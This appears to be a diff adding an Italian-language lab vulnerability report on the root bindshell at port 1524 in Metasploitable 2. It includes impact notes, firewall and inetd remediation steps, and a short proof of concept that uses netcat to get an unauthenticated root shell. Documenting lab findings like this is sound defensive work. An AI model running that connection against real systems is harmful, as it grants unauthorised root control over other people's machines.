@@ -1,0 +1,50 @@
+# 🚨 VULNERABILITÀ CRITICA: Bindshell Porta 1524/tcp
+
+## 📊 Dettagli Tecnici
+| Attributo | Valore |
+|-----------|---------|
+| **Gravità** | Critica |
+| **Porta** | 1524/tcp |
+| **Servizio** | Inetd-based bindshell |
+| **Autenticazione** | Nessuna richiesta |
+| **CVE** | N/A (Configurazione pericolosa) |
+
+## 🔍 Descrizione
+Un servizio bindshell in ascolto sulla porta 1524/tcp fornisce accesso root immediato senza alcun requisito di autenticazione. Parte della simulazione didattica di Metasploitable 2.
+
+## ⚠️ Impatto
+- Accesso root non autorizzato
+- Compromissione completa del sistema
+- Possibile punto di ingresso per attacchi successivi
+
+## 🔥 Proof of Concept
+
+# Connessione diretta al bindshell
+nc -v TARGET_IP 1524
+
+# Comandi di verifica
+whoami    # Restituisce: root
+id        # Restituisce: uid=0(root) gid=0(root)
+pwd       # Restituisce: /
+
+
+🛡️ Rimedio
+Azione Immediata (0-24 ore)
+
+# Disabilitare il servizio
+sudo nano /etc/inetd.conf  # Rimuovere la riga del bindshell
+sudo killall -HUP inetd    # Riavviare il servizio
+
+# Bloccare la porta a livello di firewall
+sudo iptables -A INPUT -p tcp --dport 1524 -j DROP
+Configurazione Sicura
+Rimuovere servizi non essenziali
+
+Implementare regole firewall restrittive
+
+Monitorare tentativi di accesso alla porta 1524
+
+📚 Riferimenti
+Metasploitable 2 Documentation
+Linux Service Management
+
